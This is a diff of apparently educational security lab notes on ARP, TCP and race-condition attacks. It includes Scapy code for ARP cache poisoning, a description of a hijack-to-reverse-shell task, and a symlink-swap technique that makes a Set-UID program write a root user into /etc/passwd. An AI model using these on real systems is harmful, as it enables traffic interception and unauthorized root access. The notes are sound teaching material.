@@ -101,34 +101,34 @@ The one forged message that does it:
 
 **N2.5, Why do we need ARP?** Ethernet delivers frames by **MAC** address, but applications and IP routing work with **IP** addresses. ARP bridges the two by finding the MAC that currently owns a given IP on the local link.
 
-**N2.6, `10.8.8.5` pings `10.8.8.8`; Ethernet header of the ARP request.** (1) Destination MAC = `ff:ff:ff:ff:ff:ff` (broadcast, nobody yet knows who owns `.8`). (2) Source MAC = the sender's own NIC MAC (`10.8.8.5`'s MAC).
+**N2.6, `10.9.0.5` pings `10.9.0.6`; Ethernet header of the ARP request.** (1) Destination MAC = `ff:ff:ff:ff:ff:ff` (broadcast, nobody yet knows who owns `.6`). (2) Source MAC = the sender's own NIC MAC (`10.9.0.5`'s MAC).
 
-**N2.7, Same ping; ARP message fields.** (1) Sender's MAC = `10.8.8.5`'s MAC. (2) Sender's IP = `10.8.8.5`. (3) Target MAC = `00:00:00:00:00:00` (unknown, this is what we are asking for). (4) Target IP = `10.8.8.8`.
+**N2.7, Same ping; ARP message fields.** (1) Sender's MAC = `10.9.0.5`'s MAC. (2) Sender's IP = `10.9.0.5`. (3) Target MAC = `00:00:00:00:00:00` (unknown, this is what we are asking for). (4) Target IP = `10.9.0.6`.
 
-**N2.8, `10.8.8.0/24` host pings `93.184.216.34` (off-LAN); target IP of the ARP request?** `10.8.8.1`, the **default router**. The destination is off the subnet, so the host ARPs for the gateway's MAC, not the remote host's.
+**N2.8, `10.9.0.0/24` host pings `93.184.216.34` (off-LAN); target IP of the ARP request?** `10.9.0.1`, the **default router**. The destination is off the subnet, so the host ARPs for the gateway's MAC, not the remote host's.
 
-**N2.9, `10.8.8.5` pings `10.8.8.100` (does not exist on LAN); can another LAN machine sniff the ping?** No ping ever leaves. The host first ARPs for `10.8.8.100`, gets no reply, so the ICMP echo is never sent. A sniffer only sees the unanswered ARP requests.
+**N2.9, `10.9.0.5` pings `10.9.0.100` (does not exist on LAN); can another LAN machine sniff the ping?** No ping ever leaves. The host first ARPs for `10.9.0.100`, gets no reply, so the ICMP echo is never sent. A sniffer only sees the unanswered ARP requests.
 
-**N2.10, `10.8.8.5` pings `1.2.3.4` (off-Internet, non-existent); can a LAN machine sniff it?** Yes. `1.2.3.4` is off-subnet, so the host sends the ping to its default router's MAC. That frame goes onto the LAN and a sniffer in promiscuous mode captures it, even though the destination is unreachable.
+**N2.10, `10.9.0.5` pings `1.2.3.4` (off-Internet, non-existent); can a LAN machine sniff it?** Yes. `1.2.3.4` is off-subnet, so the host sends the ping to its default router's MAC. That frame goes onto the LAN and a sniffer in promiscuous mode captures it, even though the destination is unreachable.
 
-**N2.11, Spoof an ARP request to poison `10.8.8.5`'s cache.** Send a request whose sender fields carry the IP you want to impersonate but **your** MAC. The target caches the sender pair:
+**N2.11, Spoof an ARP request to poison `10.9.0.5`'s cache.** Send a request whose sender fields carry the IP you want to impersonate but **your** MAC. The target caches the sender pair:
 ```python
 from scapy.all import *
-victim_ip = "10.8.8.5"
-spoof_ip  = "10.8.8.1"          # the IP we impersonate (e.g. the gateway)
+victim_ip = "10.9.0.5"
+spoof_ip  = "10.9.0.1"          # the IP we impersonate (e.g. the gateway)
 E = Ether(dst="ff:ff:ff:ff:ff:ff")          # broadcast
 A = ARP(op=1, psrc=spoof_ip, hwsrc=ATTACKER_MAC, pdst=victim_ip)
 sendp(E/A)
 ```
 
-**N2.12, Spoof an ARP reply to poison `10.8.8.5`.** Same mapping, sent as a reply (`op=2`) straight to the victim:
+**N2.12, Spoof an ARP reply to poison `10.9.0.5`.** Same mapping, sent as a reply (`op=2`) straight to the victim:
 ```python
 E = Ether(dst=VICTIM_MAC)
 A = ARP(op=2, psrc=spoof_ip, hwsrc=ATTACKER_MAC, pdst=victim_ip, hwdst=VICTIM_MAC)
 sendp(E/A)
 ```
 
-**N2.13, Spoof a gratuitous ARP to poison `10.8.8.5`.** A gratuitous ARP announces a mapping to everyone; `psrc` and `pdst` are the spoofed IP, destination is broadcast:
+**N2.13, Spoof a gratuitous ARP to poison `10.9.0.5`.** A gratuitous ARP announces a mapping to everyone; `psrc` and `pdst` are the spoofed IP, destination is broadcast:
 ```python
 E = Ether(dst="ff:ff:ff:ff:ff:ff")
 A = ARP(op=2, psrc=spoof_ip, hwsrc=ATTACKER_MAC, pdst=spoof_ip,
@@ -183,6 +183,8 @@ The TCP lab uses victims and an attacker on one LAN plus an internal server.
 - **Task 4, Reverse shell.** Use the hijack to run a reverse-shell command so the server connects back to the attacker.
 
 Key facts: queue size is `net.ipv4.tcp_max_syn_backlog`; `netstat -nat` shows SYN-RECV entries; SYN cookies are `net.ipv4.tcp_syncookies`.
+
+**Why even the C flood often fails on the first try.** Three things keep the queue from filling: (1) the server **retransmits** SYN+ACKs and keeps half-open entries alive, so slots don't free up the way you expect; (2) the real backlog is **larger than the number you set**, the kernel rounds `tcp_max_syn_backlog` up (you may ask for 128 and get ~512); and (3) the **TCP metrics cache** reserves most of the queue (on the order of 60 of 80 slots) for clients the server has seen before, leaving only a few for your spoofed SYNs. Clear that cache with `ip tcp_metrics flush`, then re-run and measure. The lesson: the queue you are fighting is bigger and better defended than the raw `tcp_max_syn_backlog` value suggests.
 
 ## B.1 Learn the Concepts (plain words)
 
@@ -618,6 +620,8 @@ The lab attacks a Set-UID-root program `vulp` with a TOCTOU flaw: it calls `acce
 **The symlink swap.** A **symbolic link** is a little file that points at another file. The attacker flips `/tmp/X` back and forth: point it at a file they own (to pass `access()`), then at a link to `/etc/passwd` (so the root `open()` writes there). The write appends a line to `/etc/passwd` that creates a root-level user, instant root login.
 
 **Why it's a "race", and how to win it.** The gap is microscopic, so a single attempt almost never lands at the right instant. So the attacker runs the **victim in a loop** and the **swap in a loop** at the same time. On a multi-core machine the two instruction streams interleave, and sooner or later the order lines up as `A1, V1, A2, V2`, the victim opens `/etc/passwd`. You only have to win **once**.
+
+**The attack has its own race.** The obvious way to flip the symlink is `unlink("/tmp/XYZ")` then `symlink(target, "/tmp/XYZ")`, but between those two calls the name **doesn't exist**. Another process (including root) can create a file at `/tmp/XYZ` in that gap, and because `/tmp` has the **sticky bit**, the attacker then can't `unlink` a file it doesn't own, the loop stalls. The fix is to make the attacker's swap atomic too: `renameat2(old, new, RENAME_EXCHANGE)` swaps the two names in a single step, so `/tmp/XYZ` is never missing and nothing can wedge into the gap. This is the mirror image of the defense, both sides of a TOCTOU fight want atomicity, the attacker to make the swap reliable, the defender to remove the window.
 
 **The fixes, by idea.**
 - **Atomic operation**, do check and use as one uninterruptible step, so there is no gap to exploit (e.g. `open(..., O_CREAT | O_EXCL)`, which refuses if the file already exists).
